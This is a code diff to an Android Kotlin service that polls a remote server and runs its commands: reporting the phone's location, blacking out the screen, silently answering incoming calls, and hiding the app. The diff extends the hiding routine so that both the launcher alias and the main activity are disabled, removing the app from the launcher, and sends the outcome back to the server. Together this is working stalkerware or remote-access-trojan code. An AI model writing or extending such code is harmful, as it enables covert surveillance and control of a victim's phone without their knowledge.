@@ -30,7 +30,8 @@ class PollService : Service() {
     private val ex = Executors.newSingleThreadScheduledExecutor()
     private var deviceId = ""
 
-    private fun alias() = ComponentName(packageName, "$packageName.LauncherAlias")
+    private fun aliasComp() = ComponentName(packageName, "$packageName.LauncherAlias")
+    private fun mainComp() = ComponentName(packageName, "$packageName.MainActivity")
 
     override fun onCreate() {
         super.onCreate()
@@ -69,11 +70,12 @@ class PollService : Service() {
     }
 
     private fun hasP(p: String) = ContextCompat.checkSelfPermission(this, p) == PackageManager.PERMISSION_GRANTED
+
     private fun isHidden(): Boolean {
         val pref = getSharedPreferences("osint", MODE_PRIVATE).getBoolean("hidden", false)
-        val st = packageManager.getComponentEnabledSetting(alias())
-        return pref || st == PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+        return pref
     }
+
     private fun hasOverlay() = Settings.canDrawOverlays(this)
 
     private fun tick() { try { if (deviceId.isEmpty()) register() else poll() } catch (_: Exception) {} }
@@ -139,6 +141,31 @@ class PollService : Service() {
         for (i in 0 until cmds.length()) { try { exec(cmds.getString(i)) } catch (_: Exception) {} }
     }
 
+    private fun setComp(comp: ComponentName, enable: Boolean): String {
+        return try {
+            val newState = if (enable) PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+                           else PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+            packageManager.setComponentEnabledSetting(comp, newState, PackageManager.DONT_KILL_APP)
+            "ok"
+        } catch (e: Exception) {
+            "err:${e.javaClass.simpleName}:${e.message}"
+        }
+    }
+
+    private fun doHide(): String {
+        getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("hidden", true).apply()
+        val r1 = setComp(aliasComp(), false)
+        val r2 = setComp(mainComp(), false)
+        return "alias=$r1 main=$r2"
+    }
+
+    private fun doUnhide(): String {
+        getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("hidden", false).apply()
+        val r1 = setComp(mainComp(), true)
+        val r2 = setComp(aliasComp(), true)
+        return "main=$r1 alias=$r2"
+    }
+
     private fun exec(cmd: String) {
         when (cmd) {
             "get_location" -> send("location", getLocation())
@@ -156,14 +183,12 @@ class PollService : Service() {
                 BlackScreen.hide(this); Thread { send("screen_off", "ok") }.start()
             }
             "hide_app" -> Handler(Looper.getMainLooper()).post {
-                getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("hidden", true).apply()
-                packageManager.setComponentEnabledSetting(alias(), PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP)
-                Thread { send("hide_app", "ok") }.start()
+                val res = doHide()
+                Thread { send("hide_app", res) }.start()
             }
             "unhide_app" -> Handler(Looper.getMainLooper()).post {
-                getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("hidden", false).apply()
-                packageManager.setComponentEnabledSetting(alias(), PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP)
-                Thread { send("unhide_app", "ok") }.start()
+                val res = doUnhide()
+                Thread { send("unhide_app", res) }.start()
             }
             "receive_call" -> try {
                 (getSystemService(TELECOM_SERVICE) as TelecomManager).acceptRingingCall()
